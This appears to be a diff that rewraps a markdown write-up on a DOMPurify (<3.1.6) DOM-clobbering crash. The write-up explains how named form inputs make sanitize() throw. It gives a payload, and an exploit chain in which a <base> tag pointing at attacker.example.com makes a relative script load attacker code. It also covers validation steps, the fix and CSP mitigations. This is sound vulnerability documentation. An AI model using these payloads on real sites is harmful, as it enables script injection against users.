@@ -2,13 +2,19 @@
 
 Fixed: DOMPurify 3.1.6
 
-**Severity:** P2 (exploitable error handler enables script injection); P3/informational with no exploitable error handler.
+**Severity:** P2 (exploitable error handler enables script injection);
+P3/informational with no exploitable error handler.
 
 ## Overview
 
-Form-based DOM clobbering causes `DOMPurify.sanitize()` to throw uncaught error. Clobbering `parentNode`, `nodeName`, `remove` properties on `<form>` → internal `_forceRemove` fails accessing clobbered properties instead of real DOM methods. Useful when app wraps `DOMPurify.sanitize()` in `try/catch` whose `catch` performs exploitable operation (dynamic script injection).
+Form-based DOM clobbering causes `DOMPurify.sanitize()` to throw uncaught error.
+Clobbering `parentNode`, `nodeName`, `remove` properties on `<form>` → internal
+`_forceRemove` fails accessing clobbered properties instead of real DOM methods.
+Useful when app wraps `DOMPurify.sanitize()` in `try/catch` whose `catch`
+performs exploitable operation (dynamic script injection).
 
-Not a sanitizer bypass — no unsanitized HTML passes through. Sanitization crashes; the crash itself is the attack primitive.
+Not a sanitizer bypass — no unsanitized HTML passes through. Sanitization
+crashes; the crash itself is the attack primitive.
 
 ## Indicators of Vulnerability
 
@@ -17,7 +23,8 @@ Not a sanitizer bypass — no unsanitized HTML passes through. Sanitization cras
 - `catch` performs sensitive operation (script loading, innerHTML write, `eval`)
 - `catch` loads scripts using relative URLs (susceptible to `<base>` hijack)
 - Missing `base-uri` CSP directive
-- Implicit global variables in app logic without `var`/`let`/`const` (clobberable via DOM IDs)
+- Implicit global variables in app logic without `var`/`let`/`const`
+  (clobberable via DOM IDs)
 
 ## How Crash Works
 
@@ -50,10 +57,12 @@ const _forceRemove = function (node) {
 
 Named `<input>` children inside `<form>` override form's own properties:
 
-1. `node.parentNode` clobbered by `<input name=parentNode>` → returns input instead of real parent
+1. `node.parentNode` clobbered by `<input name=parentNode>` → returns input
+   instead of real parent
 2. `removeChild(node)` on input throws `NotFoundError`
 3. Catch calls `node.remove()` — clobbered by `<input name=remove>`
-4. Calling HTMLInputElement as function throws `TypeError` — **uncaught**, propagates out of `DOMPurify.sanitize()`
+4. Calling HTMLInputElement as function throws `TypeError` — **uncaught**,
+   propagates out of `DOMPurify.sanitize()`
 
 ## Core Payload
 
@@ -65,9 +74,12 @@ Named `<input>` children inside `<form>` override form's own properties:
 </form>
 ```
 
-- `<input name=nodeName>` — trips `_isClobbered()` (`typeof` returns `'object'`, not `'string'`)
-- `<input name=parentNode>` — `node.parentNode` returns input instead of real parent
-- `<input name=remove>` — `node.remove` returns input instead of `Element.prototype.remove`
+- `<input name=nodeName>` — trips `_isClobbered()` (`typeof` returns `'object'`,
+  not `'string'`)
+- `<input name=parentNode>` — `node.parentNode` returns input instead of real
+  parent
+- `<input name=remove>` — `node.remove` returns input instead of
+  `Element.prototype.remove`
 
 ## Full Exploit Chain (with Base Tag Hijack)
 
@@ -105,7 +117,8 @@ Sets `window.isDevelopment` to truthy HTMLDivElement.
 <base href=https://attacker.example.com>
 ```
 
-Redirects `./logger.js` → `https://attacker.example.com/logger.js`. Crash aborts DOMPurify before `<base>` stripped.
+Redirects `./logger.js` → `https://attacker.example.com/logger.js`. Crash aborts
+DOMPurify before `<base>` stripped.
 
 ### Combined payload
 
@@ -130,9 +143,11 @@ URL-encoded:
 1. Payload written to `sharedMemo`
 2. `<div id=isDevelopment>` clobbers implicit global
 3. `<base href=...>` written to DOM before sanitization runs
-4. `DOMPurify.sanitize()` detects clobbered form, `_forceRemove` throws uncaught `TypeError`
+4. `DOMPurify.sanitize()` detects clobbered form, `_forceRemove` throws uncaught
+   `TypeError`
 5. App `catch` fires → `<script src="./logger.js">`
-6. Browser resolves relative to `https://attacker.example.com` → loads attacker JS
+6. Browser resolves relative to `https://attacker.example.com` → loads attacker
+   JS
 7. XSS achieved
 
 ## DOMPurify Fix (3.1.6)
@@ -151,9 +166,11 @@ const { remove } = Element.prototype;
 ## Validation
 
 1. Confirm DOMPurify < 3.1.6 in source, `package.json`, network response
-2. Inject minimal crash payload; observe `catch` execution (network tab showing `logger.js` request)
+2. Inject minimal crash payload; observe `catch` execution (network tab showing
+   `logger.js` request)
 3. Inject full chain; confirm attacker-controlled script execution
-4. Check CSP: `base-uri 'self'` blocks `<base>` hijack → reduces to base crash only
+4. Check CSP: `base-uri 'self'` blocks `<base>` hijack → reduces to base crash
+   only
 
 **Impact scale:**
 
@@ -163,8 +180,11 @@ const { remove } = Element.prototype;
 
 ## Key Takeaways
 
-- Crashes vs bypasses DOMPurify — no malicious HTML passes through; crash = primitive
+- Crashes vs bypasses DOMPurify — no malicious HTML passes through; crash =
+  primitive
 - Exploitability entirely dependent on `catch` block behavior
-- Form-based clobbering distinct from document-level: `<input name=X>` inside `<form>` overrides form's own named properties, not `window`
+- Form-based clobbering distinct from document-level: `<input name=X>` inside
+  `<form>` overrides form's own named properties, not `window`
 - `base-uri 'self'` CSP neutralizes `<base>` hijack component
-- Avoid sensitive operations in `catch` blocks receiving sanitizer failures from attacker input
+- Avoid sensitive operations in `catch` blocks receiving sanitizer failures from
+  attacker input
